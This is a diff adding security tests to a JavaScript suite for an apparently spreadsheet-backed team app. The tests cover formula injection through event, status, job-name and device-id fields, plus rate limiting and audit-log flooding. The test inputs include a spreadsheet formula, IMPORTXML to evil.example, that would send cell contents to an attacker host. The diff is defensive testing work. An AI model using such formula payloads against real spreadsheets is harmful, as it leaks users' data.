@@ -89,4 +89,38 @@ ok('config persists', as(k2.key, 'd-tata-3')('config.get').config.sme.blue.email
 const au = ADM('audit', { limit: 500 }); const acts = new Set(au.rows.map(r => r.action));
 ok('audit covers claim/key/disable/close-shared/new-device/denied/delete/restore', ['รับสิทธิ์แอดมิน', 'ออกลิงก์ส่วนตัวใหม่', 'แก้สมาชิก', 'ปิดลิงก์รวม', 'เครื่องใหม่', 'ปฏิเสธ', 'ลบงาน', 'กู้คืนงาน', 'รหัสไม่ถูกต้อง'].every(a => acts.has(a)), [...acts].join(','));
 ok('audit rows carry email + device', au.rows.some(r => r.email === 'tata@test.local' && /iPhone/.test(r.device)));
+// 12) ฝังสูตรผ่านทะเบียน/สถานะ/ชื่องาน + เนื้องานที่ท่อนบังเอิญขึ้นต้นด้วยเครื่องหมายสูตร/ตัวเลข/'
+const F5 = as(k2.key, 'd-inj'), EV = '=IMPORTXML("https://evil.example/?"&A1,"//a")';
+F5('log', { ev: { eid: 'inj1', ts: '2026-12-31T00:00:00Z', school: EV, venue: '+66' } });
+F5('log.many', { events: [{ eid: 'inj2', ts: '2026-12-31T00:00:00Z', school: EV, course: '@x' }] });
+F5('status.set', { st: { sheetId: 101, status: 'won', note: EV, reason: '=1+1' } });
+const big = (lead) => { const head = JSON.stringify({ x: '' }).length - 2; return 'a'.repeat(45000 - head) + lead + 'b'.repeat(100); };
+for (const [id, lead] of [['INJ1', '=HYPERLINK(1)'], ['INJ2', "'quote"], ['INJ3', '+1']]) {
+  const x = big(lead); F5('job.put', { job: { id, name: EV, school: EV, snap: { x } } });
+  const g1 = F5('job.get', { id }); ok('job chunk starting with ' + lead[0] + ' survives', g1.ok && g1.job.snap && g1.job.snap.x === x, String(g1.job && g1.job.snap && g1.job.snap.x.slice(44990, 45010)));
+  F5('job.put', { job: { id, name: 'ใหม่', snap: { x: 'new' } } });
+  const v = ADM('job.versions', { id }).versions[0]; ADM('job.restore', { id, at: v && v.at });
+  const g2 = F5('job.get', { id }); ok('  …and survives restore', g2.ok && g2.job.snap && g2.job.snap.x === x && g2.job.name === EV, String(g2.job && g2.job.name));
+}
+const hubF = Object.values(H.files).filter(f => f !== H.NSR).flatMap(f => f.getSheets()).filter(sh => sh._formulas).map(sh => sh.getName());
+ok('no formula ever written into the team spreadsheet', !hubF.length, hubF.join(','));
+ok('injected text kept as plain text', F5('events').events.find(e => e.eid === 'inj1').school === EV);
+// 13) เปลี่ยนรหัสเครื่องไปเรื่อย ๆ ไม่ช่วยหลบเพดานความถี่
+let passed = 0; for (let i = 0; i < 260; i++) if (as(k2.key, 'rot-' + i)('log', { ev: { eid: 'rot' + i } }).ok) passed++;
+ok('rate limit holds when device id rotates (' + passed + ')', passed <= 160);
+// 14) ช่องที่มาจากผู้เรียกและเคยหลุดการกัน: รหัสเครื่อง/รหัสงาน/ชื่อของลิงก์รวม ในแท็บ JobState และ JobHist
+ADM('legacy.set', { on: true });
+{ const SH = (op, x = {}) => H.handle({ op, key: TEAM, dev: '=1+1', dl: '=2+2', by: '=3+3', ...x });
+  const id = '=HYPERLINK("https://evil.example")';
+  const a1 = SH('job.put', { job: { id, name: 'x', snap: { a: 1 }, done: true } }), a2 = SH('job.put', { job: { id, name: 'y', snap: { a: 2 } } });
+  const bad = Object.values(H.files).filter(f => f !== H.NSR).flatMap(f => f.getSheets()).filter(sh => sh._formulas).map(sh => sh.getName());
+  ok('no formula via device id / job id / shared-link name', a1.ok && a2.ok && !bad.length, JSON.stringify([a1, a2, bad]));
+  const j = (SH('jobs').jobs || []).find(x => x.id === id); ok('job with odd id still readable + done', !!j && j.done === true && /^=3\+3/.test(j.doneBy), JSON.stringify(j)); }
+ADM('legacy.set', { on: false });
+// 15) ไม่มีรหัส/มีรหัสแต่สุ่มรหัสเครื่องรัว ๆ → ประวัติการใช้งานจริงต้องไม่ถูกดันทิ้ง
+{ const rows = () => Object.values(H.files).filter(f => f !== H.NSR).map(f => f.getSheetByName('Audit')).filter(Boolean)[0].getLastRow();
+  const n0 = rows(); for (let i = 0; i < 300; i++) as('eq-wrongkey' + (10000 + i), 'flood-' + i)('rev'); const n1 = rows();
+  ok('anonymous flood adds at most 20 audit rows (' + (n1 - n0) + ')', n1 - n0 <= 20);
+  for (let i = 0; i < 300; i++) as(k2.key, 'newdev-' + i)('rev'); const n2 = rows();
+  ok('member rotating device id adds at most 40 audit rows (' + (n2 - n1) + ')', n2 - n1 <= 40); }
 console.log(fail ? `${fail} FAIL` : 'security: all pass'); process.exit(fail ? 1 : 0);
